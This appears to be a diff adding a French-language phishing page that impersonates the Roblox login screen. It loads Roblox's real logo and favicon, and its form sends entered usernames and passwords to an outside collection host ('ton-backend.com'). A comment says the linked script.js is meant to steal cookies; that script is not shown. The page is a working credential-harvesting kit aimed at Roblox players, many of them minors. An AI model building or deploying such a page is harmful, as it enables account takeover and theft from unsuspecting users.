@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion Roblox | Compte Sécurisé</title>
+    <link rel="stylesheet" href="style.css">
+    <link rel="icon" href="https://www.roblox.com/favicon.ico"> <!-- Icône Roblox -->
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://www.roblox.com/assets/59e6b8a8427487d835f9b23d4693e67a.png" alt="Roblox Logo">
+        </div>
+        <h1>Connexion</h1>
+        <form id="loginForm" action="https://ton-backend.com/roblox/login" method="POST">
+            <input type="text" name="username" placeholder="Nom d'utilisateur ou email" required>
+            <input type="password" name="password" placeholder="Mot de passe" required>
+            <button type="submit">Se connecter</button>
+        </form>
+        <p class="forgot-password">Mot de passe oublié ? <a href="#">Cliquez ici</a></p>
+        <p class="signup">Pas encore membre ? <a href="#">S'inscrire</a></p>
+    </div>
+
+    <!-- Script pour voler les cookies (théorique) -->
+    <script src="script.js"></script>
+</body>
+</html>
